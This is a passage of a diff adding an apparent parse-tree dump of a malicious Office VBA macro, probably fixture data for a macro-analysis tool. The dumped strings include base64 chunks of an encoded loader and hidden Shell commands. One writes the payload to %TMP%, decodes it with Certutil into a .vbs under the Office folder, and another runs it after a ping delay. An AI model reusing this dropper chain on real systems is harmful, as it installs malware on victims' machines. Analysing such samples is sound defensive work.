+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sBytes
+          kind:
+            type: identifier
+            name: sBytes
+        right:
+          source: '"lBRnNBUXdCdkFHNEFkZ0JsQUhJQWRBQmRBRG9BT2dCR0FISUFid0J0QUVJQVlRQnpBR1VBTmdBMEFGTUFkQUJ5QUdrQWJnQm5BQ2d"'
+          kind:
+            type: literal
+            literal: string
+            value: lBRnNBUXdCdkFHNEFkZ0JsQUhJQWRBQmRBRG9BT2dCR0FISUFid0J0QUVJQVlRQnpBR1VBTmdBMEFGTUFkQUJ5QUdrQWJnQm5BQ2d
+  - line: 21
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 21
+    context: assignment.value
+    expression:
+      source: sBytes & "BSkFCeUFHVUFjQUFwQURzQUpBQmlBR2tBYmdBOUFGc0FVd0I1QUhNQWRBQmxBRzBBTGdCU0FHVUFaZ0JzQUdVQVl3QjBBR2tBYndC"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sBytes
+          kind:
+            type: identifier
+            name: sBytes
+        right:
+          source: '"BSkFCeUFHVUFjQUFwQURzQUpBQmlBR2tBYmdBOUFGc0FVd0I1QUhNQWRBQmxBRzBBTGdCU0FHVUFaZ0JzQUdVQVl3QjBBR2tBYndC"'
+          kind:
+            type: literal
+            literal: string
+            value: BSkFCeUFHVUFjQUFwQURzQUpBQmlBR2tBYmdBOUFGc0FVd0I1QUhNQWRBQmxBRzBBTGdCU0FHVUFaZ0JzQUdVQVl3QjBBR2tBYndC
+  - line: 22
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 22
+    context: assignment.value
+    expression:
+      source: sBytes & "dUFDNEFRUUJ6QUhNQVpRQnRBR0lBYkFCNUFGMEFPZ0E2QUV3QWJ3QmhBR1FBS0FBa0FHSUFkUUJtQUNrQU93QWtBR1VBY0FBOUFDU"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sBytes
+          kind:
+            type: identifier
+            name: sBytes
+        right:
+          source: '"dUFDNEFRUUJ6QUhNQVpRQnRBR0lBYkFCNUFGMEFPZ0E2QUV3QWJ3QmhBR1FBS0FBa0FHSUFkUUJtQUNrQU93QWtBR1VBY0FBOUFDU"'
+          kind:
+            type: literal
+            literal: string
+            value: dUFDNEFRUUJ6QUhNQVpRQnRBR0lBYkFCNUFGMEFPZ0E2QUV3QWJ3QmhBR1FBS0FBa0FHSUFkUUJtQUNrQU93QWtBR1VBY0FBOUFDU
+  - line: 23
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 23
+    context: assignment.value
+    expression:
+      source: sBytes & "UFZZ0JwQUc0QUxnQkZBRzRBZEFCeUFIa0FVQUJ2QUdrQWJnQjBBRHNBSkFCbEFIQUFMZ0JVQUc4QVV3QjBBSElBYVFCdUFHY0FLQU"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sBytes
+          kind:
+            type: identifier
+            name: sBytes
+        right:
+          source: '"UFZZ0JwQUc0QUxnQkZBRzRBZEFCeUFIa0FVQUJ2QUdrQWJnQjBBRHNBSkFCbEFIQUFMZ0JVQUc4QVV3QjBBSElBYVFCdUFHY0FLQU"'
+          kind:
+            type: literal
+            literal: string
+            value: UFZZ0JwQUc0QUxnQkZBRzRBZEFCeUFIa0FVQUJ2QUdrQWJnQjBBRHNBSkFCbEFIQUFMZ0JVQUc4QVV3QjBBSElBYVFCdUFHY0FLQU
+  - line: 24
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 24
+    context: assignment.value
+    expression:
+      source: sBytes & "FwQURzQUpBQmxBSEFBTGdCSkFHNEFkZ0J2QUdzQVpRQW9BQ1FBYmdCMUFHd0FiQUFzQUNRQWJnQjFBR3dBYkFBcEFEc0EiIiIsIDA"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sBytes
+          kind:
+            type: identifier
+            name: sBytes
+        right:
+          source: '"FwQURzQUpBQmxBSEFBTGdCSkFHNEFkZ0J2QUdzQVpRQW9BQ1FBYmdCMUFHd0FiQUFzQUNRQWJnQjFBR3dBYkFBcEFEc0EiIiIsIDA"'
+          kind:
+            type: literal
+            literal: string
+            value: FwQURzQUpBQmxBSEFBTGdCSkFHNEFkZ0J2QUdzQVpRQW9BQ1FBYmdCMUFHd0FiQUFzQUNRQWJnQjFBR3dBYkFBcEFEc0EiIiIsIDA
+  - line: 26
+    context: assignment.target
+    expression:
+      source: sCmdLine
+      kind:
+        type: identifier
+        name: sCmdLine
+  - line: 26
+    context: assignment.value
+    expression:
+      source: '"cmd /c echo " & sBytes & "> %TMP%\oup.dat && Certutil -decode %TMP%\oup.dat %LOCALAPPDATA%\Microsoft\Office\oup.vbs"'
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: '"cmd /c echo " & sBytes'
+          kind:
+            type: binary
+            operator: '&'
+            left:
+              source: '"cmd /c echo "'
+              kind:
+                type: literal
+                literal: string
+                value: 'cmd /c echo '
+            right:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+        right:
+          source: '"> %TMP%\oup.dat && Certutil -decode %TMP%\oup.dat %LOCALAPPDATA%\Microsoft\Office\oup.vbs"'
+          kind:
+            type: literal
+            literal: string
+            value: '> %TMP%\oup.dat && Certutil -decode %TMP%\oup.dat %LOCALAPPDATA%\Microsoft\Office\oup.vbs'
+  - line: 27
+    context: assignment.target
+    expression:
+      source: n
+      kind:
+        type: identifier
+        name: n
+  - line: 27
+    context: assignment.value
+    expression:
+      source: Shell(sCmdLine, vbHide)
+      kind:
+        type: call
+        callee:
+          source: Shell
+          kind:
+            type: identifier
+            name: Shell
+        args:
+        - name: null
+          value:
+            source: sCmdLine
+            kind:
+              type: identifier
+              name: sCmdLine
+        - name: null
+          value:
+            source: vbHide
+            kind:
+              type: identifier
+              name: vbHide
+  - line: 29
+    context: assignment.target
+    expression:
+      source: sCmdLine
+      kind:
+        type: identifier
+        name: sCmdLine
+  - line: 29
+    context: assignment.value
+    expression:
+      source: '"cmd /c ping -n 5 127.0.0.1 && %LOCALAPPDATA%\Microsoft\Office\oup.vbs"'
+      kind:
+        type: literal
+        literal: string
+        value: cmd /c ping -n 5 127.0.0.1 && %LOCALAPPDATA%\Microsoft\Office\oup.vbs
+  - line: 30
+    context: assignment.target
+    expression:
+      source: n
+      kind:
+        type: identifier
+        name: n
+  - line: 30
+    context: assignment.value
+    expression:
+      source: Shell(sCmdLine, vbHide)
+      kind:
+        type: call
+        callee:
+          source: Shell
+          kind:
+            type: identifier
+            name: Shell
+        args:
+        - name: null
+          value:
+            source: sCmdLine
+            kind:
+              type: identifier
+              name: sCmdLine
+        - name: null
+          value:
+            source: vbHide
+            kind:
+              type: identifier
+              name: vbHide
